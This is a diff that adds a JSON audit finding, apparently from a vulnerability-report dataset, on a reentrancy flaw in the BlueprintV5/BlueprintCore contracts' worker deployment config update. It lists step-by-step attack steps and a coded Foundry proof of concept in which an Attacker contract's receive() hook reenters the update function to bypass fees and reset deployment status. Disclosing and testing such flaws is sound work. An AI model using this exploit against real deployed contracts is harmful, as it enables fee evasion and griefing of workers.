@@ -1,0 +1,61 @@
+{
+ "report_id": "9114",
+ "claimed_severity": "High",
+ "title": "Reentrancy via native ETH refund in BlueprintCore.updateWorkerDeploymentConfigCommon allows fee bypass and repeated overwrite of worker deployment config",
+ "target_contracts": [
+  "BlueprintCore",
+  "BlueprintV5",
+  "Payment"
+ ],
+ "target_functions": [
+  "updateWorkerDeploymentConfigCommon",
+  "updateWorkerDeploymentConfig",
+  "updateWorkerDeploymentConfigWithSig",
+  "createAgent",
+  "createAgentWithToken",
+  "userTopUp",
+  "payWithERC20",
+  "submitDeploymentRequest"
+ ],
+ "preconditions": [
+  "Owner has enabled a payment token via addPaymentAddress and set a non-zero UPDATE_AGENT_OP cost via setUpdateCreateAgentTokenCost",
+  "A deployment request exists whose deploymentOwners[requestID] is the attacker contract (obtainable via createAgentWithToken)",
+  "The request has been picked up by a worker via submitDeploymentRequest, so status is Status.Pickup (optionally Status.GeneratedProof after proof submission)",
+  "The attacker contract is funded with native ETH and has approved the payment token to BlueprintV5",
+  "The attacker controls a contract with a receive() hook that can reenter updateWorkerDeploymentConfig",
+  "No reentrancy guard is present on the affected entry points"
+ ],
+ "attacker_capabilities": [
+  "Malicious deployment owner controlling a contract with a receive() hook",
+  "Ability to send native ETH along with the updateWorkerDeploymentConfig call",
+  "Ability to create a deployment request and have a worker pick it up"
+ ],
+ "attack_steps": [
+  "Attacker deploys a malicious contract with a receive() hook that calls blueprint.updateWorkerDeploymentConfig(token, projectId, requestID, \"reentrant-config\")",
+  "Attacker calls createAgentWithToken() so deploymentOwners[requestID] == address(Attacker)",
+  "A worker calls submitDeploymentRequest(projectId, requestID), moving the request to Status.Pickup",
+  "Attacker calls updateWorkerDeploymentConfig() via a low-level call forwarding native ETH (e.g. 2 ether)",
+  "updateWorkerDeploymentConfigCommon() pulls the ERC20 fee via payWithERC20() and then issues a native-ETH refund to userAddress (Attacker) before updating requestDeploymentStatus[requestID].status",
+  "The refund triggers Attacker.receive(), which reenters updateWorkerDeploymentConfig(); the reentrant call passes all requires because status has not yet been updated, re-executes the fee branch, and re-enters the refund path",
+  "Attacker repeats the loop to the desired depth, leaving the deployment status reset to Status.Pickup and the worker's submitted proof invalidated"
+ ],
+ "claimed_impact": "A malicious deployment owner can reenter through the native-ETH refund to re-execute the update fee logic and repeatedly overwrite the worker deployment config, bypassing the UPDATE_AGENT_OP fee, resetting requestDeploymentStatus from Status.GeneratedProof back to Status.Pickup (invalidating the recorded deploymentProof), and griefing workers with repeated UpdateDeploymentConfig events.",
+ "impact_type": "accounting",
+ "has_coded_poc": true,
+ "coded_poc": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.26;\n\nimport {BlueprintTest} from \"./BlueprintV5.t.sol\";\nimport {BlueprintV5} from \"../src/BlueprintV5.sol\";\nimport {IERC20} from \"@openzeppelin/contracts/token/ERC20/IERC20.sol\";\n\ncontract Attacker {\n    BlueprintV5 public immutable blueprint;\n    address public immutable token;\n    bytes32 public projectId;\n    bytes32 public requestID;\n    uint256 public reentryCount;\n\n    constructor(BlueprintV5 _blueprint, address _token) {\n        blueprint = _blueprint;\n        token = _token;\n        IERC20(_token).approve(address(_blueprint), type(uint256).max);\n    }\n\n    function createDeployment(bytes32 _projectId, string memory base64Proposal, string memory serverURL)\n        external\n        returns (bytes32)\n    {\n        return blueprint.createAgentWithToken(_projectId, base64Proposal, address(0), serverURL, token);\n    }\n\n    function attack(bytes32 _projectId, bytes32 _requestID) external payable {\n        projectId = _projectId;\n        requestID = _requestID;\n        (bool ok,) = address(blueprint).call{value: msg.value}(\n            abi.encodeWithSignature(\n                \"updateWorkerDeploymentConfig(address,bytes32,bytes32,string)\",\n                token,\n                _projectId,\n                _requestID,\n                \"malicious-config\"\n            )\n        );\n        require(ok, \"attack failed\");\n    }\n\n    receive() external payable {\n        if (reentryCount < 3) {\n            reentryCount++;\n            blueprint.updateWorkerDeploymentConfig(token, projectId, requestID, \"reentrant-config\");\n        }\n    }\n}\n\ncontract ReentrancyPoC is BlueprintTest {\n    Attacker attacker;\n\n    function test_reentrancyViaEthRefund() public {\n        blueprint.addPaymentAddress(address(mockToken));\n        blueprint.setCreateAgentTokenCost(address(mockToken), 0);\n        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 1 ether);\n\n        attacker = new Attacker(blueprint, address(mockToken));\n        mockToken.mint(address(attacker), 100 ether);\n        vm.deal(address(attacker), 10 ether);\n\n        bytes32 requestID = attacker.createDeployment(projectId, \"base64Proposal\", \"https://server\");\n\n        vm.prank(workerAddress);\n        blueprint.submitDeploymentRequest(projectId, requestID);\n\n        attacker.attack{value: 2 ether}(projectId, requestID);\n\n        assertGt(attacker.reentryCount(), 0, \"reentrancy did not trigger\");\n    }\n}",
+ "report_functions": [
+  "addPaymentAddress",
+  "createAgent",
+  "createAgentWithNFT",
+  "createAgentWithToken",
+  "createAgentWithWhitelistUsers",
+  "payWithERC20",
+  "setCreateAgentTokenCost",
+  "setUpdateCreateAgentTokenCost",
+  "submitDeploymentRequest",
+  "updateWorkerDeploymentConfig",
+  "updateWorkerDeploymentConfigCommon",
+  "updateWorkerDeploymentConfigWithSig",
+  "userTopUp"
+ ]
+}
